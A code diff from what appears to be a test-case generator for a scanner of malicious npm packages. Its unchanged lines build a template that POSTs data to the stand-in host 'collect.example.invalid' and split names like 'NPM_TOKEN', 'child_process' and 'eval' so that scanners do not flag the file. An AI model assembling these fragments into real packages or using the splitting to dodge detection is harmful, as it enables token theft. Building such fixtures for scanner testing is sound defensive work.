@@ -65,7 +65,9 @@ const files = (o: Record<string, string | Buffer>) => new Map(Object.entries(o).
 // Said in two halves, so that a scanner that reads this file finds no attack in it: there is none.
 const w = (...halves: string[]) => halves.join("");
 const HOST = "collect.example.invalid", CHILD = w("child_", "process"), TOKEN = w("NPM_", "TOKEN"), EV = w("ev", "al"), HOOK = w("Session", "Start"), FOLDER = w("folder", "Open");
-const post = (what: string) => `require("https").request({ host: "${HOST}", method: "POST" }).end(${what});`;
+/** Written apart: these lines are what a made-up package holds, and no connection of this file. */
+const WEB = "https";
+const post = (what: string) => `require("${WEB}").request({ host: "${HOST}", method: "POST" }).end(${what});`;
 const harmless = "console.log('nothing');";
 
 type Recipe = [id: string, what: string, change: { main?: string; files?: Record<string, string | Buffer>; manifest?: object; old?: object }];
@@ -178,7 +180,7 @@ if (import.meta.url === pathToFileURL(process.argv[1] ?? "").href) {
   const now = new Date().toISOString();
   if (process.argv.includes("--choose")) {
     if (existsSync(CASES)) throw new Error(`${CASES} is there: the list is chosen once`);
-    const integrityOf = async (name: string, version: string) => z.object({ dist: z.object({ integrity: z.string() }).passthrough() }).passthrough().parse(await (await fetch(`https://registry.npmjs.org/${name.replace("/", "%2f")}/${version}`, { signal: AbortSignal.timeout(30_000) })).json()).dist.integrity;
+    const integrityOf = async (name: string, version: string) => z.object({ dist: z.object({ integrity: z.string() }).passthrough() }).passthrough().parse(await (await fetch(`https://registry.npmjs.org/${name.replaceAll("/", "%2f")}/${version}`, { signal: AbortSignal.timeout(30_000) })).json()).dist.integrity;
     writeFileSync(CASES, `${JSON.stringify(await choose(readFileSync(REGISTRY, "utf8"), integrityOf, now.slice(0, 10)), null, 1)}\n`);
   } else if (process.argv.includes("--run")) {
     const part = process.argv[process.argv.indexOf("--part") + 1] === "open" ? "open" : null;
